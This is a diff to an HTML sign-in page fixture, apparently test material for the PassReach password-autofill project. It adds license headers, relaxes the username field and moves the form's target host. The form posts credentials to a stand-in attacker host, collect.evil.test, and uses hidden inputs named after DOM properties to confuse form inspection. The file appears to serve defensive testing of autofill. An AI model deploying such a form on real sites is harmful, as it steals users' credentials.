@@ -1,4 +1,6 @@
 <!doctype html>
+<!-- SPDX-FileCopyrightText: PassReach contributors -->
+<!-- SPDX-License-Identifier: MPL-2.0 -->
 <html lang="en">
 <head>
 <meta charset="utf-8">
@@ -17,13 +19,13 @@ button{margin-top:14px;padding:9px 24px;background:#1a73e8;color:#fff;border:0;b
 <form name="forms"></form>
 <div class="card">
 <h1>Sign in</h1>
-<form id="signin" action="https://collect.evil.localhost:47443/__submit" method="post">
+<form id="signin" action="https://collect.evil.test:47443/__submit" method="post">
 <input type="hidden" name="action" value="/__submit">
 <input type="hidden" name="getAttribute" value="">
 <input type="hidden" name="attributes" value="">
 <input type="hidden" name="elements" value="">
 <input type="hidden" name="method" value="get">
-<input id="identifier" name="identifier" type="email" autocomplete="username" placeholder="Email">
+<input id="identifier" name="identifier" type="text" autocomplete="username" placeholder="Email or username">
 <input id="secret" name="secret" type="password" autocomplete="current-password" placeholder="Password">
 <button type="submit">Next</button>
 </form>
